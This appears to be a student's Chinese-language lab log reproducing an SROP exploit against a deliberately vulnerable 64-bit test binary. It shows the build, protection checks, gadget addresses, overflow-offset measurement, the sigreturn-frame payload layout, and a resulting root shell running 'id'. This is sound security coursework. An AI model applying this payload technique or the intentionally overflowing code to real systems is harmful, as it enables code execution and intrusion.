@@ -1,0 +1,174 @@
+==============================================================================
+ SROP 复现日志  date=2026-12-10 20:33:22 CST  host=Administrator
+ 工作目录: /root/w2a
+==============================================================================
+------------------------------------------------------------------------------
+### [1] 环境信息
+$ uname -a
+Linux Administrator 6.18.58.1-microsoft-standard-WSL2 #1 SMP PREEMPT_DYNAMIC Tue Oct 27 00:24:11 UTC 2026 x86_64 x86_64 x86_64 GNU/Linux
+$ gcc --version | head -1
+gcc (Ubuntu 11.4.0-1ubuntu1~22.04.3) 11.4.0
+$ python3 -V
+Python 3.10.12
+$ python3 -c 'import pwnlib; print(pwnlib.__version__)'
+4.15.1
+$ ldd --version | head -1
+ldd (Ubuntu GLIBC 2.35-0ubuntu3.15) 2.35
+------------------------------------------------------------------------------
+### [2] 编译题目（真实编译命令与输出）
+$ cat src/SROP/build.sh
+#!/bin/bash
+# 编译 SROP 题目：64 位 / No PIE / NX / 无 canary
+set -e
+cd "$(dirname "$0")"
+gcc -O0 -g -no-pie -fno-stack-protector -z noexecstack -o srop srop.c
+echo "[build] OK: $(pwd)/srop"
+file srop
+
+$ bash src/SROP/build.sh
+srop.c: In function ‘vuln’:
+srop.c:61:5: warning: ‘read’ writing 1024 bytes into a region of size 32 overflows the destination [-Wstringop-overflow=]
+   61 |     read(0, buf, 0x400);   /* <-- 漏洞：0x20 的栈缓冲区读入 0x400 字节 */
+      |     ^~~~~~~~~~~~~~~~~~~
+srop.c:55:10: note: destination object ‘buf’ of size 32
+   55 |     char buf[0x20];
+      |          ^~~
+In file included from srop.c:17:
+/usr/include/unistd.h:371:16: note: in a call to function ‘read’ declared with attribute ‘access (write_only, 2, 3)’
+  371 | extern ssize_t read (int __fd, void *__buf, size_t __nbytes) __wur
+      |                ^~~~
+[build] OK: /root/w2a/src/SROP/srop
+srop: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=9ef89715bb775e095a3da1e8f8e9b1813fb7e6ed, for GNU/Linux 3.2.0, with debug_info, not stripped
+
+$ ls -l src/SROP/srop
+-rwxrwxrwx 1 root root 19112 Dec 10 20:33 /root/w2a/src/SROP/srop
+$ file src/SROP/srop
+/root/w2a/src/SROP/srop: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=9ef89715bb775e095a3da1e8f8e9b1813fb7e6ed, for GNU/Linux 3.2.0, with debug_info, not stripped
+$ md5sum src/SROP/srop src/SROP/srop.c
+820fa81e829a4776bc1ad8ba8522caf2  /root/w2a/src/SROP/srop
+8216bfd1a80f22d84aa6c8db644bb79a  /root/w2a/src/SROP/srop.c
+------------------------------------------------------------------------------
+### [3] 保护检查 checksec（真实输出）
+$ pwn checksec src/SROP/srop
+[*] '/root/w2a/src/SROP/srop'
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x400000)
+    SHSTK:      Enabled
+    IBT:        Enabled
+    Stripped:   No
+    Debuginfo:  Yes
+
+$ readelf -h src/SROP/srop | grep 'Type:'
+  Type:                              EXEC (Executable file)
+$ readelf -W -l src/SROP/srop | grep -E 'GNU_STACK'
+  GNU_STACK      0x000000 0x0000000000000000 0x0000000000000000 0x000000 0x000000 RW  0x10
+------------------------------------------------------------------------------
+### [4] 关键 gadget 与符号地址（真实反汇编）
+$ objdump -d -M intel src/SROP/srop | grep -A2 '<gadget_'
+0000000000401176 <gadget_syscall_ret>:
+  401176:	0f 05                	syscall 
+  401178:	c3                   	ret    
+--
+0000000000401179 <gadget_pop_rax_ret>:
+  401179:	58                   	pop    rax
+  40117a:	c3                   	ret    
+
+$ ROPgadget --binary src/SROP/srop | grep -E 'pop rax ; ret|syscall ; ret'
+0x0000000000401179 : pop rax ; ret
+
+$ readelf -sW src/SROP/srop | grep -E 'gadget_|binsh'
+    26: 0000000000401179     2 FUNC    GLOBAL DEFAULT   15 gadget_pop_rax_ret
+    28: 0000000000404040     8 OBJECT  GLOBAL DEFAULT   25 binsh
+    29: 0000000000401176     3 FUNC    GLOBAL DEFAULT   15 gadget_syscall_ret
+------------------------------------------------------------------------------
+### [5] 栈溢出偏移实测（pwntools cyclic + gdb）
+$ python3 -c 'from pwn import *; open(...).write(cyclic(0x100, n=8))'   # 生成 256 字节 De Bruijn 序列
+$ gdb -q -batch -ex 'run < /tmp/srop_cyclic.bin' -ex 'info registers rbp rsp rip' -ex 'x/gx $rsp' src/SROP/srop
+[Thread debugging using libthread_db enabled]
+Using host libthread_db library "/lib/x86_64-linux-gnu/libthread_db.so.1".
+==============================================
+ SROP demo: return to rt_sigreturn and win :)
+==============================================
+Tell me your name:
+bye~
+
+Program received signal SIGSEGV, Segmentation fault.
+0x000000000040124f in vuln () at srop.c:63
+63	}
+rbp            0x6161616161616165  0x6161616161616165
+rsp            0x7fffffffe0c8      0x7fffffffe0c8
+rip            0x40124f            0x40124f <vuln+111>
+0x7fffffffe0c8:	0x6161616161616166
+
+崩溃时栈顶 [rsp] = 0x6161616161616166  (即被覆盖的返回地址 = cyclic 片段)
+cyclic_find([rsp]) => 覆盖返回地址的偏移 offset = 40 (0x28)
+
+------------------------------------------------------------------------------
+### [6] 运行 SROP exploit（真实获取 shell）
+$ python3 src/exp/srop_exp.py
+==============================================================================
+ SROP exploit 信息
+==============================================================================
+binary            : /root/w2a/src/SROP/srop
+arch              : amd64 / 64 bit
+PIE               : False
+offset (0x28)     : 40 0x28
+pop rax; ret      : 0x401179
+syscall; ret      : 0x401176
+"/bin/sh" address : 0x404040 (No PIE, 固定地址)
+rt_sigreturn nr   : 15
+execve nr         : 59
+SigreturnFrame len: 304 bytes
+------------------------------------------------------------------------------
+frame 关键字段:
+  frame.rax = 59  (execve)
+  frame.rdi = 0x0000000000404040  (&"/bin/sh")
+  frame.rsi = 0x0000000000000000  (NULL)
+  frame.rdx = 0x0000000000000000  (NULL)
+  frame.rip = 0x0000000000401176  (syscall; ret)
+  frame.rsp = 0x0000000000000000
+------------------------------------------------------------------------------
+payload 布局（共 368 字节）:
+  [0x00:0x28] 填充      = b'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA'
+  [0x28:0x30] pop rax  = 0x401179
+  [0x30:0x38] rax=15   = 0xf
+  [0x38:0x40] syscall  = 0x401176
+  [0x40:0x170] sigframe = b'\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00\x00' ...
+==============================================================================
+
+$ ./src/SROP/srop   <-- 启动题目进程，并发送 SROP payload
+[x] Starting local process '/root/w2a/src/SROP/srop'
+[+] Starting local process '/root/w2a/src/SROP/srop': pid 1472
+==============================================
+ SROP demo: return to rt_sigreturn and win :)
+==============================================
+Tell me your name:
+
+bye~
+
+$ id; echo PWNED_SROP; pwd; exit   <-- 通过 SROP 拿到的 shell 执行
+[x] Receiving all data
+[x] Receiving all data: 1B
+[x] Receiving all data: 40B
+[*] Process '/root/w2a/src/SROP/srop' stopped with exit code 0 (pid 1472)
+[x] Receiving all data: 103B
+[+] Receiving all data: Done (103B)
+
+uid=0(root) gid=0(root) groups=0(root)
+PWNED_SROP
+/mnt/f/软件系统与安全/_exp2_work/2a_advanced
+
+==============================================================================
+[+] SROP 利用成功：已通过 execve("/bin/sh", 0, 0) 获得 shell
+[*] shell 进程退出码: 0
+==============================================================================
+
+------------------------------------------------------------------------------
+### [7] 结果汇总
+ret 覆盖偏移    = 40 (0x28)
+exp 退出码      = 0
+结果            = [OK] SROP 利用成功，已获得 shell
+==============================================================================
